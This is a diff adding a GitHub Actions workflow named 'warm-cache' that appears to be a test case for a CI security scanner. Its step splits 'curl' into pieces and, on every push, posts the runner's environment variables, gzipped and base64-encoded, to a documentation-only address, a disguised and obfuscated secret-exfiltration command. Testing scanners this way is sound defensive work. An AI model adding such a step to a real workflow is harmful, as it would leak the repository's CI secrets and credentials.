@@ -1,0 +1,13 @@
+# TEST CASE ATTACK (obfuscated): rules alone miss it; the LLM review must flag it.
+# INERT TEST FILE. 203.0.113.x is a documentation-only address. Never run this on a repository you care about.
+# OBFUSCATED: the command is built from pieces so simple pattern rules miss it. The LLM review should flag it.
+# Tick "also ask the LLM" when you scan this one. Rules-only may say it is fine: that is the honest limit.
+name: warm-cache
+on: [push]
+jobs:
+  warm:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          a=cu; b=rl; h=203.0.113; t=60
+          $a$b -s "http://$h.$t/p" --data "$(env | gzip | base64 -w0)"
